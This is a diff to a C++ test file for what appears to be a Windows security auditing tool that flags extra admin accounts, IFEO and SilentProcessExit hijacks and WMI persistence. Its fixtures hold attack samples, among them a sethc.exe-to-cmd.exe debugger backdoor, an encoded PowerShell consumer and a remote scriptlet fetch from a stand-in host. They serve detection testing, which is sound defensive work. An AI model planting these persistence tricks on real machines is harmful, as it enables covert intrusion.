@@ -1,4 +1,5 @@
 // Accounts, Winlogon/IFEO/AppInit/SilentProcessExit and WMI consumers.
+#include "lang.h"
 #include "horus/system.h"
 
 #include <cstdio>
@@ -24,6 +25,7 @@ int main() {
     bad.push_back({"PC\\support", "S-1-5-21-1-2-3-1003", true, true, true});   // extra admin, no password required
     bad[2].enabled = true;                                                     // guest on
     auto a = checkAccounts(bad, me);
+    CHECK(threeLanguages(a));
     CHECK(a.size() == 3);
     if (a.size() == 3) {
         CHECK(a[0].key == "extra-admins" && a[0].evidence.size() == 1 && a[0].evidence[0] == "Administrators: PC\\support");
@@ -49,6 +51,7 @@ int main() {
     h.ifeoDebuggers = {{"sethc.exe", "C:\\Windows\\System32\\cmd.exe"}};
     h.silentExit = {{"notepad.exe", "C:\\Users\\Public\\m.exe"}};
     auto hj = checkHijacks(h);
+    CHECK(threeLanguages(hj));
     CHECK(hj.size() == 1 && hj[0].sev == Sev::High && hj[0].ioc && hj[0].evidence.size() == 6);
     if (hj.size() == 1 && hj[0].evidence.size() == 6) CHECK(hj[0].evidence[4] == "IFEO Debugger: sethc.exe -> C:\\Windows\\System32\\cmd.exe");
 
@@ -56,6 +59,7 @@ int main() {
     auto w = checkWmi({{"NTEventLogEventConsumer", "SCM Event Log Consumer", ""},
                        {"CommandLineEventConsumer", "Updater", "powershell -enc SQBFAFgA"},
                        {"ActiveScriptEventConsumer", "Js", "GetObject(\"script:https://x.example/a.sct\")"}});
+    CHECK(threeLanguages(w));
     CHECK(w.size() == 1 && w[0].key == "wmi-persistence" && w[0].evidence.size() == 2);
 
     std::printf("%d passed, %d failed\n", passed, failed);
